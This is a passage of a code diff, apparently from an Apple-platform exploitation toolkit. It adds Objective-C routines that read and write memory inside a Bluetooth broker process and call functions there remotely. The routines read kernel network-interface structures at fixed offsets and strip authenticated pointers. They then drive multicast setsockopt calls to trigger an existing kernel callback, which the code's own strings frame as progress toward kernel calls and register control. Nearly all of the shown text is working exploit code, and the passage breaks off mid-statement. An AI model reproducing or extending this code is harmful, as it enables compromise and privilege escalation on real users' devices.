@@ -18,6 +18,7 @@
 #include <mach/vm_param.h>
 #include <mach-o/loader.h>
 #include <net/if.h>
+#include <netinet/in.h>
 #include <stdint.h>
 #include <stdlib.h>
 #include <sys/ioctl.h>
@@ -866,12 +867,9 @@ void CNDPhysicalBluetoothIOUserEthernetBrokerProbeRun(
 #define CND_BT_SELECTOR_CREATE_POLLS 40U
 #define CND_BT_SELECTOR_CLEANUP_POLLS 60U
 #define CND_BT_SELECTOR_POLL_US 50000U
-#define CND_BT_SELECTOR_BSD_READY_POLLS 40U
-#define CND_BT_SELECTOR_BSD_READY_POLL_US 50000U
 #define CND_BT_SELECTOR_IFNET_LIST_LIMIT 256U
-#define CND_BT_SELECTOR_FLAGS_REQUEST_OFFSET 0x240U
-#define CND_BT_SELECTOR_UNICAST_REQUEST_OFFSET 0x280U
-#define CND_BT_SELECTOR_MULTICAST_REQUEST_OFFSET 0x2c0U
+#define CND_BT_SELECTOR_INDEX_CONTROL_REQUEST_OFFSET 0x200U
+#define CND_BT_SELECTOR_INDEX_MULTICAST_REQUEST_OFFSET 0x300U
 
 enum {
     CNDPhysicalBluetoothSelectorIOMachPortObjectOffset = 0x20,
@@ -890,6 +888,7 @@ enum {
     CNDPhysicalBluetoothSelectorIfnetReferenceFlagsOffset = 0x78,
     CNDPhysicalBluetoothSelectorIfnetIndexOffset = 0xb8,
     CNDPhysicalBluetoothSelectorIfnetUnitOffset = 0xba,
+    CNDPhysicalBluetoothSelectorIfnetFlagsOffset = 0xbe,
     CNDPhysicalBluetoothSelectorLegacyIfOutputOffset = 0x238,
     CNDPhysicalBluetoothSelectorIfnetCheckMultiOffset = 0x2a8,
     CNDPhysicalBluetoothSelectorIfnetProtoHashCountOffset = 0x2b0,
@@ -1162,12 +1161,48 @@ static BOOL CNDPhysicalBluetoothSelectorReadIfnetName(
     return name != nil;
 }
 
+/* Mirror XNU ifunit_extract(): every trailing decimal digit belongs to the
+ * unit.  A driver stem that itself ends in digits therefore cannot be
+ * addressed through name-based ifreq ioctls when the concatenated xname is
+ * ambiguous (for example c26 + 8 -> c268, parsed back as c + 268). */
+static BOOL CNDPhysicalBluetoothSelectorParseIfunitName(
+    NSString *xname, NSString **stemOut, int *unitOut)
+{
+    if (stemOut) *stemOut = @"";
+    if (unitOut) *unitOut = -1;
+    const char *source = xname.UTF8String;
+    if (source == NULL) return NO;
+    size_t length = strlen(source);
+    if (length < 2 || length > IFNAMSIZ ||
+        (source[0] >= '0' && source[0] <= '9')) {
+        return NO;
+    }
+    size_t cursor = length;
+    int unit = 0;
+    int multiplier = 1;
+    while (cursor > 0) {
+        char value = source[cursor - 1];
+        if (value < '0' || value > '9') break;
+        unit += (value - '0') * multiplier;
+        if (unit > 1000000) return NO;
+        multiplier *= 10;
+        cursor--;
+    }
+    if (cursor == 0 || cursor == length) return NO;
+    NSString *stem = [[NSString alloc] initWithBytes:source
+        length:cursor encoding:NSUTF8StringEncoding];
+    if (stem.length == 0) return NO;
+    if (stemOut) *stemOut = stem;
+    if (unitOut) *unitOut = unit;
+    return YES;
+}
+
 static NSDictionary<NSString *, id> *
 CNDPhysicalBluetoothSelectorCaptureIfnetLookupJoin(
     NSString *stage, uint64_t ifnet, NSString *expectedBSDName)
 {
     _Static_assert(IFNAMSIZ == 16,
-        "schema-9 ifnet names require the pinned 16-byte ABI");
+        "selector ifnet names require the pinned 16-byte ABI");
     NSMutableDictionary<NSString *, id> *result =
         [NSMutableDictionary dictionary];
     result[@"stage"] = stage ?: @"unknown";
@@ -1188,8 +1223,13 @@ CNDPhysicalBluetoothSelectorCaptureIfnetLookupJoin(
     uint64_t xnamePointer = 0;
     uint64_t linkNextRaw = 0;
     uint64_t linkPreviousRaw = 0;
+    uint64_t protoHashCount = 0;
+    uint64_t protoHashRaw = 0;
+    uint64_t protoHash = 0;
+    uint64_t pfInetBucketRaw = 0;
     uint16_t ifnetIndex = 0;
     int16_t ifnetUnit = -1;
+    uint16_t ifnetFlags = 0;
     BOOL targetValid = CNDPhysicalBluetoothSelectorKernelObject(ifnet);
     BOOL fieldsRead = targetValid &&
         CNDPhysicalBluetoothSelectorReadU64Checked(
@@ -1211,7 +1251,30 @@ CNDPhysicalBluetoothSelectorCaptureIfnetLookupJoin(
         CNDPhysicalBluetoothSelectorReadChecked(
             ifnet + CNDPhysicalBluetoothSelectorIfnetUnitOffset,
             &ifnetUnit, sizeof(ifnetUnit),
+            &readAttempts, &readSuccesses) &&
+        CNDPhysicalBluetoothSelectorReadChecked(
+            ifnet + CNDPhysicalBluetoothSelectorIfnetFlagsOffset,
+            &ifnetFlags, sizeof(ifnetFlags),
+            &readAttempts, &readSuccesses) &&
+        CNDPhysicalBluetoothSelectorReadU64Checked(
+            ifnet +
+                CNDPhysicalBluetoothSelectorIfnetProtoHashCountOffset,
+            &protoHashCount, &readAttempts, &readSuccesses) &&
+        CNDPhysicalBluetoothSelectorReadU64Checked(
+            ifnet + CNDPhysicalBluetoothSelectorIfnetProtoHashOffset,
+            &protoHashRaw, &readAttempts, &readSuccesses);
+
+    if (fieldsRead) {
+        protoHash = CNDPhysicalBluetoothSelectorStripDataPointer(
+            protoHashRaw);
+    }
+    BOOL protoHashShapeExact = fieldsRead && protoHashCount == 4 &&
+        CNDPhysicalBluetoothSelectorVirtualAddress(protoHash);
+    BOOL pfInetBucketRead = protoHashShapeExact &&
+        CNDPhysicalBluetoothSelectorReadU64Checked(
+            protoHash, &pfInetBucketRaw,
             &readAttempts, &readSuccesses);
+    BOOL pfInetBucketEmpty = pfInetBucketRead && pfInetBucketRaw == 0;
 
     char nameBytes[IFNAMSIZ] = {0};
     char xnameBytes[IFNAMSIZ] = {0};
@@ -1232,6 +1295,14 @@ CNDPhysicalBluetoothSelectorCaptureIfnetLookupJoin(
         [xname isEqualToString:expectedBSDName];
     BOOL prefixUnitMatches = nameRead && expectedBSDName.length > 0 &&
         [reconstructed isEqualToString:expectedBSDName];
+    NSString *parsedStem = @"";
+    int parsedUnit = -1;
+    BOOL parserValid = CNDPhysicalBluetoothSelectorParseIfunitName(
+        expectedBSDName, &parsedStem, &parsedUnit);
+    BOOL parserMatchesIfnet = parserValid && nameRead &&
+        [parsedStem isEqualToString:name] && parsedUnit == ifnetUnit;
+    BOOL parserAmbiguous = parserValid && prefixUnitMatches &&
+        !parserMatchesIfnet;
 
     result[@"targetValid"] = @(targetValid);
     result[@"targetFieldsRead"] = @(fieldsRead);
@@ -1253,9 +1324,29 @@ CNDPhysicalBluetoothSelectorCaptureIfnetLookupJoin(
         [NSData dataWithBytes:xnameBytes length:sizeof(xnameBytes)]);
     result[@"ifIndex"] = @(ifnetIndex);
     result[@"ifUnit"] = @(ifnetUnit);
+    result[@"ifFlags"] = @(ifnetFlags);
+    result[@"ifFlagsHex"] = [NSString stringWithFormat:@"0x%04x",
+        ifnetFlags];
+    result[@"ifFlagsMulticast"] = @(
+        (ifnetFlags & IFF_MULTICAST) != 0);
     result[@"ifNameUnitReconstruction"] = reconstructed;
     result[@"ifXNameMatchesExpectedBSDName"] = @(xnameMatches);
     result[@"ifNameUnitMatchesExpectedBSDName"] = @(prefixUnitMatches);
+    result[@"ifunitParserValid"] = @(parserValid);
+    result[@"ifunitParsedStem"] = parsedStem;
+    result[@"ifunitParsedUnit"] = @(parsedUnit);
+    result[@"ifunitParserMatchesIfnet"] = @(parserMatchesIfnet);
+    result[@"ifunitParserAmbiguous"] = @(parserAmbiguous);
+    result[@"nameBasedIfreqAddressable"] = @(parserMatchesIfnet);
+    result[@"ifProtoHashCount"] = @(protoHashCount);
+    result[@"ifProtoHashRaw"] =
+        CNDPhysicalBluetoothBrokerHex(protoHashRaw);
+    result[@"ifProtoHash"] = CNDPhysicalBluetoothBrokerHex(protoHash);
+    result[@"ifProtoHashShapeExact"] = @(protoHashShapeExact);
+    result[@"pfInetBucketRead"] = @(pfInetBucketRead);
+    result[@"pfInetBucketRaw"] =
+        CNDPhysicalBluetoothBrokerHex(pfInetBucketRaw);
+    result[@"pfInetProtocolBucketEmpty"] = @(pfInetBucketEmpty);
     result[@"ifLinkNextRaw"] =
         CNDPhysicalBluetoothBrokerHex(linkNextRaw);
     result[@"ifLinkNext"] = CNDPhysicalBluetoothBrokerHex(
@@ -2074,6 +2165,10 @@ static int CNDPhysicalBluetoothSelectorRemoteIntResult(uint64_t raw)
     return (int32_t)(uint32_t)raw;
 }
 
+#if 0
+/* Schema 9 name-based ifreq route retained only as historical source context.
+ * XNU ifunit_extract makes c26<unit> names structurally unaddressable, so
+ * schema 10 compiles no caller or helper for this path. */
 static BOOL CNDPhysicalBluetoothSelectorRemoteIoctl(
     int socketFD, unsigned long command, uint64_t requestAddress,
     uint64_t errnoAddress, NSString *reportPrefix,
@@ -2359,6 +2454,83 @@ static BOOL CNDPhysicalBluetoothSelectorWaitForBSDInterface(
     report[@"callbackConsumptionFlagsBeforeRead"] = @(responseRead);
     return reached;
 }
+#endif
+
+static BOOL CNDPhysicalBluetoothSelectorRemoteSetSockOpt(
+    int socketFD, int level, int option, uint64_t requestAddress,
+    socklen_t requestLength, uint64_t errnoAddress,
+    NSString *reportPrefix, NSMutableDictionary<NSString *, id> *report,
+    const void *pristineRequest, int *resultOut, int *errnoOut)
+{
+    if (resultOut) *resultOut = -1;
+    if (errnoOut) *errnoOut = 0;
+    if (socketFD < 0 || requestAddress == 0 || requestLength == 0 ||
+        requestLength > sizeof(struct group_req) || errnoAddress == 0 ||
+        reportPrefix.length == 0 || report == nil ||
+        pristineRequest == NULL || !remote_call_current_success()) {
+        return NO;
+    }
+
+    BOOL requestWritten = remote_write(
+        requestAddress, pristineRequest, requestLength);
+    uint8_t requestReadback[sizeof(struct group_req)] = {0};
+    BOOL requestRead = requestWritten && remote_read(
+        requestAddress, requestReadback, requestLength);
+    BOOL requestBytesExact = requestRead && memcmp(
+        requestReadback, pristineRequest, requestLength) == 0;
+    report[[reportPrefix stringByAppendingString:@"RequestWritten"]] = @(
+        requestWritten);
+    report[[reportPrefix stringByAppendingString:@"RequestRead"]] = @(
+        requestRead);
+    report[[reportPrefix stringByAppendingString:@"RequestBytesExact"]] = @(
+        requestBytesExact);
+    report[[reportPrefix stringByAppendingString:@"RequestReadbackHex"]] =
+        requestRead ? CNDPhysicalBluetoothSelectorDataHex(
+            [NSData dataWithBytes:requestReadback length:requestLength]) : @"";
+    report[[reportPrefix stringByAppendingString:
+        @"RequestValidationPassed"]] = @(
+            requestWritten && requestRead && requestBytesExact);
+    report[[reportPrefix stringByAppendingString:@"Level"]] = @(level);
+    report[[reportPrefix stringByAppendingString:@"Option"]] = @(option);
+    report[[reportPrefix stringByAppendingString:@"RequestAddress"]] =
+        CNDPhysicalBluetoothBrokerHex(requestAddress);
+    report[[reportPrefix stringByAppendingString:@"RequestLength"]] = @(
+        requestLength);
+    if (!requestWritten || !requestRead || !requestBytesExact) {
+        report[[reportPrefix stringByAppendingString:@"ErrnoCleared"]] = @NO;
+        report[[reportPrefix stringByAppendingString:@"CallHealthy"]] = @NO;
+        report[[reportPrefix stringByAppendingString:@"Result"]] = @(-1);
+        report[[reportPrefix stringByAppendingString:@"Errno"]] = @(0);
+        report[[reportPrefix stringByAppendingString:@"ErrnoCaptured"]] = @NO;
+        return NO;
+    }
+
+    int clearedErrno = 0;
+    BOOL errnoCleared = remote_write(
+        errnoAddress, &clearedErrno, sizeof(clearedErrno));
+    uint64_t rawResult = errnoCleared ? do_remote_call_stable(
+        CND_BT_BROKER_CALL_TIMEOUT_MS, "setsockopt",
+        (uint64_t)(uint32_t)socketFD, (uint64_t)(uint32_t)level,
+        (uint64_t)(uint32_t)option, requestAddress,
+        (uint64_t)requestLength, 0, 0, 0) : UINT64_MAX;
+    BOOL callHealthy = errnoCleared && remote_call_current_success();
+    int result = CNDPhysicalBluetoothSelectorRemoteIntResult(rawResult);
+    int capturedErrno = 0;
+    BOOL errnoCaptured = callHealthy && remote_read(
+        errnoAddress, &capturedErrno, sizeof(capturedErrno));
+    report[[reportPrefix stringByAppendingString:@"ErrnoCleared"]] = @(
+        errnoCleared);
+    report[[reportPrefix stringByAppendingString:@"CallHealthy"]] = @(
+        callHealthy);
+    report[[reportPrefix stringByAppendingString:@"Result"]] = @(result);
+    report[[reportPrefix stringByAppendingString:@"Errno"]] = @(
+        capturedErrno);
+    report[[reportPrefix stringByAppendingString:@"ErrnoCaptured"]] = @(
+        errnoCaptured);
+    if (resultOut) *resultOut = result;
+    if (errnoOut) *errnoOut = capturedErrno;
+    return errnoCleared && callHealthy && errnoCaptured;
+}
 
 static BOOL CNDPhysicalBluetoothSelectorConsumeStockCallback(
     uint64_t remoteScratch, uint64_t expectedRegistryID,
@@ -2368,6 +2540,363 @@ static BOOL CNDPhysicalBluetoothSelectorConsumeStockCallback(
     NSMutableArray<NSDictionary<NSString *, id> *> *lifecycleTimeline,
     NSMutableDictionary<NSString *, id> *report)
 {
+#define CND_SCHEMA10_SET(_key, _value) report[@_key] = (_value)
+    _Static_assert(
+        CND_BT_SELECTOR_INDEX_CONTROL_REQUEST_OFFSET +
+                sizeof(struct group_req) <=
+            CND_BT_SELECTOR_INDEX_MULTICAST_REQUEST_OFFSET,
+        "schema-10 index requests must not overlap");
+    _Static_assert(
+        CND_BT_SELECTOR_INDEX_MULTICAST_REQUEST_OFFSET +
+                sizeof(struct group_req) <= CND_BT_SELECTOR_PAYLOAD_OFFSET,
+        "schema-10 index requests must not overlap serialized properties");
+
+    CND_SCHEMA10_SET("callbackConsumptionAttempted", @YES);
+    CND_SCHEMA10_SET("callbackConsumptionRunsInsideTarget", @YES);
+    CND_SCHEMA10_SET("callbackConsumptionTargetProcess",
+        @CND_BT_BROKER_PROCESS);
+    CND_SCHEMA10_SET("callbackConsumptionCallbackFieldWriteAttempted", @NO);
+    CND_SCHEMA10_SET("callbackConsumptionKernelWriteAttempted", @NO);
+    CND_SCHEMA10_SET("callbackConsumptionGlobalFieldWriteAttempted", @NO);
+    CND_SCHEMA10_SET("callbackConsumptionNameBasedIoctlAttempted", @NO);
+    CND_SCHEMA10_SET("callbackConsumptionIndexNativeStrategy",
+        @"AF_INET MCAST_JOIN_GROUP selects ifindex2ifnet directly");
+    CND_SCHEMA10_SET("callbackConsumptionStaticPath",
+        @"inp_join_group -> in_getmulti -> if_addmulti -> dlil_resolve_multi -> if_check_multi");
+    CND_SCHEMA10_SET("callbackConsumptionClaimBoundary",
+        @"With the exact PF_INET protocol bucket empty, a valid multicast group and exact ifindex reach dlil_resolve_multi without a protocol resolver; EAFNOSUPPORT is accepted only while the observed stock ether_check_multi callback remains exact before and after. This proves one bounded existing callback consumption, not kcall, chosen PC/registers, or executable-memory admission.");
+
+    NSString *beforeIfnet = report[
+        @"createdInterfaceObservationBackingIfnet"];
+    NSString *beforeField = report[
+        @"createdInterfaceObservationCheckMultiField"];
+    NSString *beforeRaw = report[
+        @"createdInterfaceObservationCheckMultiRaw"];
+    NSString *beforeTarget = report[
+        @"createdInterfaceObservationCheckMultiTarget"];
+    BOOL beforeObservationExact =
+        [report[@"createdInterfaceStockCheckMultiObserved"] boolValue] &&
+        [beforeIfnet isKindOfClass:NSString.class] && beforeIfnet.length > 0 &&
+        [beforeField isKindOfClass:NSString.class] && beforeField.length > 0 &&
+        [beforeRaw isKindOfClass:NSString.class] && beforeRaw.length > 0 &&
+        [beforeTarget isKindOfClass:NSString.class] && beforeTarget.length > 0;
+    CND_SCHEMA10_SET("callbackConsumptionBeforeObservationExact",
+        @(beforeObservationExact));
+    CND_SCHEMA10_SET("callbackConsumptionBeforeIfnet", beforeIfnet ?: @"");
+    CND_SCHEMA10_SET("callbackConsumptionBeforeCheckMultiField",
+        beforeField ?: @"");
+    CND_SCHEMA10_SET("callbackConsumptionBeforeCheckMultiRaw",
+        beforeRaw ?: @"");
+    CND_SCHEMA10_SET("callbackConsumptionBeforeCheckMultiTarget",
+        beforeTarget ?: @"");
+
+    NSDictionary<NSString *, id> *lookupBefore =
+        CNDPhysicalBluetoothSelectorCaptureIfnetLookupJoin(
+            @"before-index-native-trigger", expectedIfnet,
+            expectedBSDName);
+    CND_SCHEMA10_SET("callbackConsumptionIfnetLookupJoinBefore",
+        lookupBefore);
+    BOOL lookupBeforeExact = [lookupBefore[@"lookupJoinExact"] boolValue];
+    BOOL parserAmbiguous =
+        [lookupBefore[@"ifunitParserAmbiguous"] boolValue];
+    BOOL nameBasedAddressable =
+        [lookupBefore[@"nameBasedIfreqAddressable"] boolValue];
+    BOOL multicastFlagBefore =
+        [lookupBefore[@"ifFlagsMulticast"] boolValue];
+    BOOL pfInetBucketEmptyBefore =
+        [lookupBefore[@"pfInetProtocolBucketEmpty"] boolValue];
+    uint16_t ifnetIndex =
+        (uint16_t)[lookupBefore[@"ifIndex"] unsignedIntValue];
+    BOOL indexIdentityExact = lookupBeforeExact && parserAmbiguous &&
+        !nameBasedAddressable && multicastFlagBefore &&
+        pfInetBucketEmptyBefore && ifnetIndex != 0;
+    CND_SCHEMA10_SET("callbackConsumptionIfunitParserAmbiguous",
+        @(parserAmbiguous));
+    CND_SCHEMA10_SET("callbackConsumptionNameBasedIfreqAddressable",
+        @(nameBasedAddressable));
+    CND_SCHEMA10_SET("callbackConsumptionIfIndex", @(ifnetIndex));
+    CND_SCHEMA10_SET("callbackConsumptionMulticastFlagBefore",
+        @(multicastFlagBefore));
+    CND_SCHEMA10_SET("callbackConsumptionPFInetBucketEmptyBefore",
+        @(pfInetBucketEmptyBefore));
+    CND_SCHEMA10_SET("callbackConsumptionIndexIdentityExact",
+        @(indexIdentityExact));
+    if (lifecycleTimeline != nil) {
+        [lifecycleTimeline addObject:
+            CNDPhysicalBluetoothSelectorCaptureLifecycleSample(
+                @"pre-index-native-trigger", targetTask,
+                targetConnection, expectedInterfaceObject)];
+    }
+
+    struct group_req controlRequest = {0};
+    struct group_req multicastRequest = {0};
+    controlRequest.gr_interface = ifnetIndex;
+    struct sockaddr_in *controlGroup =
+        (struct sockaddr_in *)(void *)&controlRequest.gr_group;
+    controlGroup->sin_len = sizeof(*controlGroup);
+    controlGroup->sin_family = AF_INET;
+    uint32_t multicastHostAddress = UINT32_C(0xeffe0000) |
+        (nonce & UINT32_C(0x0000ffff));
+    uint32_t controlHostAddress = multicastHostAddress ^
+        UINT32_C(0x80000000);
+    controlGroup->sin_addr.s_addr = htonl(controlHostAddress);
+    multicastRequest = controlRequest;
+    struct sockaddr_in *multicastGroup =
+        (struct sockaddr_in *)(void *)&multicastRequest.gr_group;
+    multicastGroup->sin_addr.s_addr = htonl(multicastHostAddress);
+    unsigned int differingBits = 0;
+    const uint8_t *controlBytes = (const uint8_t *)&controlRequest;
+    const uint8_t *multicastBytes = (const uint8_t *)&multicastRequest;
+    for (size_t i = 0; i < sizeof(controlRequest); i++) {
+        differingBits += (unsigned int)__builtin_popcount(
+            (unsigned int)(controlBytes[i] ^ multicastBytes[i]));
+    }
+    BOOL oneBitDifferential = differingBits == 1 &&
+        (controlHostAddress ^ multicastHostAddress) ==
+            UINT32_C(0x80000000);
+    CND_SCHEMA10_SET("callbackConsumptionAddressDifference",
+        @"ipv4-multicast-class-high-bit-only");
+    CND_SCHEMA10_SET("callbackConsumptionOneBitDifferentialExact",
+        @(oneBitDifferential));
+    CND_SCHEMA10_SET("callbackConsumptionDifferingBitCount",
+        @(differingBits));
+    CND_SCHEMA10_SET("callbackConsumptionControlGroupHostOrder",
+        ([NSString stringWithFormat:@"0x%08x", controlHostAddress]));
+    CND_SCHEMA10_SET("callbackConsumptionMulticastGroupHostOrder",
+        ([NSString stringWithFormat:@"0x%08x", multicastHostAddress]));
+    CND_SCHEMA10_SET("callbackConsumptionExpectedControlErrno", @(EINVAL));
+    CND_SCHEMA10_SET("callbackConsumptionExpectedControlErrnoName",
+        @"EINVAL");
+    CND_SCHEMA10_SET("callbackConsumptionExpectedCallbackErrno",
+        @(EAFNOSUPPORT));
+    CND_SCHEMA10_SET("callbackConsumptionExpectedCallbackErrnoName",
+        @"EAFNOSUPPORT");
+    CND_SCHEMA10_SET("callbackConsumptionExpectedAbsentErrno",
+        @(EADDRNOTAVAIL));
+    CND_SCHEMA10_SET("callbackConsumptionExpectedAbsentErrnoName",
+        @"EADDRNOTAVAIL");
+
+    uint64_t controlRequestAddress = remoteScratch +
+        CND_BT_SELECTOR_INDEX_CONTROL_REQUEST_OFFSET;
+    uint64_t multicastRequestAddress = remoteScratch +
+        CND_BT_SELECTOR_INDEX_MULTICAST_REQUEST_OFFSET;
+    CND_SCHEMA10_SET("callbackConsumptionControlRequestAddress",
+        CNDPhysicalBluetoothBrokerHex(controlRequestAddress));
+    CND_SCHEMA10_SET("callbackConsumptionMulticastRequestAddress",
+        CNDPhysicalBluetoothBrokerHex(multicastRequestAddress));
+    BOOL requestShapeExact = oneBitDifferential && remoteScratch != 0 &&
+        remoteScratch != UINT64_MAX && expectedRegistryID != 0;
+    CND_SCHEMA10_SET("callbackConsumptionRequestsPrepared",
+        @(requestShapeExact));
+
+    uint64_t errnoAddress = requestShapeExact && beforeObservationExact &&
+        indexIdentityExact ? do_remote_call_stable(
+            CND_BT_BROKER_CALL_TIMEOUT_MS, "__error",
+            0, 0, 0, 0, 0, 0, 0, 0) : 0;
+    BOOL errnoAddressResolved = errnoAddress != 0 &&
+        remote_call_current_success();
+    CND_SCHEMA10_SET("callbackConsumptionRemoteErrnoAddressResolved",
+        @(errnoAddressResolved));
+
+    int socketFD = -1;
+    int socketErrno = 0;
+    BOOL socketCallHealthy = NO;
+    if (errnoAddressResolved) {
+        int zero = 0;
+        BOOL errnoCleared = remote_write(
+            errnoAddress, &zero, sizeof(zero));
+        uint64_t rawSocket = errnoCleared ? do_remote_call_stable(
+            CND_BT_BROKER_CALL_TIMEOUT_MS, "socket",
+            AF_INET, SOCK_DGRAM, 0, 0, 0, 0, 0, 0) : UINT64_MAX;
+        socketCallHealthy = errnoCleared && remote_call_current_success();
+        socketFD = CNDPhysicalBluetoothSelectorRemoteIntResult(rawSocket);
+        if (socketCallHealthy && socketFD < 0) {
+            (void)remote_read(errnoAddress, &socketErrno,
+                sizeof(socketErrno));
+        }
+    }
+    BOOL socketOpened = socketCallHealthy && socketFD >= 0;
+    CND_SCHEMA10_SET("callbackConsumptionRemoteSocketCallHealthy",
+        @(socketCallHealthy));
+    CND_SCHEMA10_SET("callbackConsumptionRemoteSocketFD", @(socketFD));
+    CND_SCHEMA10_SET("callbackConsumptionRemoteSocketErrno", @(socketErrno));
+    CND_SCHEMA10_SET("callbackConsumptionRemoteSocketOpened",
+        @(socketOpened));
+
+    BOOL preparationPassed = beforeObservationExact && indexIdentityExact &&
+        requestShapeExact && errnoAddressResolved && socketOpened;
+    CND_SCHEMA10_SET("callbackConsumptionPreparationPassed",
+        @(preparationPassed));
+    int controlResult = -1;
+    int controlErrno = 0;
+    BOOL controlCall = preparationPassed &&
+        CNDPhysicalBluetoothSelectorRemoteSetSockOpt(
+            socketFD, IPPROTO_IP, MCAST_JOIN_GROUP,
+            controlRequestAddress, sizeof(controlRequest), errnoAddress,
+            @"callbackConsumptionIndexControl", report,
+            &controlRequest, &controlResult, &controlErrno);
+    BOOL controlBranchExact = controlCall && controlResult == -1 &&
+        controlErrno == EINVAL;
+    CND_SCHEMA10_SET("callbackConsumptionIndexControlAttempted",
+        @(preparationPassed));
+    CND_SCHEMA10_SET("callbackConsumptionIndexControlBranchExact",
+        @(controlBranchExact));
+
+    int multicastResult = -1;
+    int multicastErrno = 0;
+    BOOL multicastAttempted = controlBranchExact;
+    if (multicastAttempted) {
+        CND_SCHEMA10_SET("callbackTriggerAttempted", @YES);
+        CND_SCHEMA10_SET("callbackInvocationAttempted", @YES);
+    }
+    BOOL multicastCall = multicastAttempted &&
+        CNDPhysicalBluetoothSelectorRemoteSetSockOpt(
+            socketFD, IPPROTO_IP, MCAST_JOIN_GROUP,
+            multicastRequestAddress, sizeof(multicastRequest), errnoAddress,
+            @"callbackConsumptionIndexMulticast", report,
+            &multicastRequest, &multicastResult, &multicastErrno);
+    BOOL callbackResultExact = multicastCall && multicastResult == -1 &&
+        multicastErrno == EAFNOSUPPORT;
+    CND_SCHEMA10_SET("callbackConsumptionIndexMulticastAttempted",
+        @(multicastAttempted));
+    CND_SCHEMA10_SET("callbackConsumptionIndexNativeCallbackResultExact",
+        @(callbackResultExact));
+
+    int leaveResult = -1;
+    int leaveErrno = 0;
+    BOOL leaveAttempted = multicastAttempted && socketOpened &&
+        remote_call_current_success();
+    BOOL leaveCall = leaveAttempted &&
+        CNDPhysicalBluetoothSelectorRemoteSetSockOpt(
+            socketFD, IPPROTO_IP, MCAST_LEAVE_GROUP,
+            multicastRequestAddress, sizeof(multicastRequest), errnoAddress,
+            @"callbackConsumptionIndexLeave", report,
+            &multicastRequest, &leaveResult, &leaveErrno);
+    int absenceResult = leaveResult;
+    int absenceErrno = leaveErrno;
+    BOOL absenceCall = leaveCall;
+    if (leaveCall && leaveResult == 0) {
+        absenceCall = CNDPhysicalBluetoothSelectorRemoteSetSockOpt(
+            socketFD, IPPROTO_IP, MCAST_LEAVE_GROUP,
+            multicastRequestAddress, sizeof(multicastRequest), errnoAddress,
+            @"callbackConsumptionIndexAbsence", report,
+            &multicastRequest, &absenceResult, &absenceErrno);
+    }
+    BOOL membershipAbsent = absenceCall && absenceResult == -1 &&
+        absenceErrno == EADDRNOTAVAIL;
+    CND_SCHEMA10_SET("callbackConsumptionIndexLeaveAttempted",
+        @(leaveAttempted));
+    CND_SCHEMA10_SET("callbackConsumptionMembershipAbsent",
+        @(membershipAbsent));
+    CND_SCHEMA10_SET("callbackConsumptionMembershipCleanupComplete",
+        @(!multicastAttempted || membershipAbsent));
+
+    if (lifecycleTimeline != nil) {
+        [lifecycleTimeline addObject:
+            CNDPhysicalBluetoothSelectorCaptureLifecycleSample(
+                @"post-index-native-trigger", targetTask,
+                targetConnection, expectedInterfaceObject)];
+    }
+    NSDictionary<NSString *, id> *lookupAfter =
+        CNDPhysicalBluetoothSelectorCaptureIfnetLookupJoin(
+            @"after-index-native-trigger", expectedIfnet,
+            expectedBSDName);
+    CND_SCHEMA10_SET("callbackConsumptionIfnetLookupJoinAfter", lookupAfter);
+    BOOL lookupAfterExact = [lookupAfter[@"lookupJoinExact"] boolValue];
+    BOOL indexStable =
+        (uint16_t)[lookupAfter[@"ifIndex"] unsignedIntValue] == ifnetIndex;
+    BOOL parserAmbiguousAfter =
+        [lookupAfter[@"ifunitParserAmbiguous"] boolValue];
+    BOOL multicastFlagAfter =
+        [lookupAfter[@"ifFlagsMulticast"] boolValue];
+    BOOL pfInetBucketEmptyAfter =
+        [lookupAfter[@"pfInetProtocolBucketEmpty"] boolValue];
+    BOOL indexIdentityStable = lookupAfterExact && indexStable &&
+        parserAmbiguousAfter && multicastFlagAfter &&
+        pfInetBucketEmptyAfter;
+    CND_SCHEMA10_SET("callbackConsumptionIfnetLookupJoinExact",
+        @(lookupBeforeExact && lookupAfterExact));
+    CND_SCHEMA10_SET("callbackConsumptionIfIndexStable", @(indexStable));
+    CND_SCHEMA10_SET("callbackConsumptionIfunitParserAmbiguousAfter",
+        @(parserAmbiguousAfter));
+    CND_SCHEMA10_SET("callbackConsumptionMulticastFlagAfter",
+        @(multicastFlagAfter));
+    CND_SCHEMA10_SET("callbackConsumptionPFInetBucketEmptyAfter",
+        @(pfInetBucketEmptyAfter));
+    CND_SCHEMA10_SET("callbackConsumptionIndexIdentityStable",
+        @(indexIdentityStable));
+
+    int socketCloseResult = -1;
+    BOOL socketCloseCallHealthy = NO;
+    if (socketOpened && remote_call_current_success()) {
+        uint64_t rawClose = do_remote_call_stable(
+            CND_BT_BROKER_CALL_TIMEOUT_MS, "close",
+            (uint64_t)(uint32_t)socketFD, 0, 0, 0, 0, 0, 0, 0);
+        socketCloseCallHealthy = remote_call_current_success();
+        socketCloseResult =
+            CNDPhysicalBluetoothSelectorRemoteIntResult(rawClose);
+    }
+    BOOL socketClosed = socketOpened && socketCloseCallHealthy &&
+        socketCloseResult == 0;
+    CND_SCHEMA10_SET("callbackConsumptionRemoteSocketCloseCallHealthy",
+        @(socketCloseCallHealthy));
+    CND_SCHEMA10_SET("callbackConsumptionRemoteSocketCloseResult",
+        @(socketCloseResult));
+    CND_SCHEMA10_SET("callbackConsumptionRemoteSocketClosed",
+        @(socketClosed));
+
+    NSMutableDictionary<NSString *, id> *postObservation =
+        [NSMutableDictionary dictionary];
+    BOOL postObserved =
+        CNDPhysicalBluetoothSelectorObserveCreatedInterfaceCallback(
+            expectedRegistryID, expectedBSDName, callerPID,
+            postObservation, NULL, NULL);
+    CND_SCHEMA10_SET("callbackConsumptionPostObservation", postObservation);
+    NSString *afterIfnet = postObservation[
+        @"createdInterfaceObservationBackingIfnet"];
+    NSString *afterField = postObservation[
+        @"createdInterfaceObservationCheckMultiField"];
+    NSString *afterRaw = postObservation[
+        @"createdInterfaceObservationCheckMultiRaw"];
+    NSString *afterTarget = postObservation[
+        @"createdInterfaceObservationCheckMultiTarget"];
+    BOOL ifnetStable = postObserved && [beforeIfnet isEqual:afterIfnet];
+    BOOL fieldStable = postObserved && [beforeField isEqual:afterField];
+    BOOL rawStable = postObserved && [beforeRaw isEqual:afterRaw];
+    BOOL targetStable = postObserved && [beforeTarget isEqual:afterTarget];
+    CND_SCHEMA10_SET("callbackConsumptionPostObservationPassed",
+        @(postObserved));
+    CND_SCHEMA10_SET("callbackConsumptionIfnetStable", @(ifnetStable));
+    CND_SCHEMA10_SET("callbackConsumptionCheckMultiFieldStable",
+        @(fieldStable));
+    CND_SCHEMA10_SET("callbackConsumptionCheckMultiRawStable", @(rawStable));
+    CND_SCHEMA10_SET("callbackConsumptionCheckMultiTargetStable",
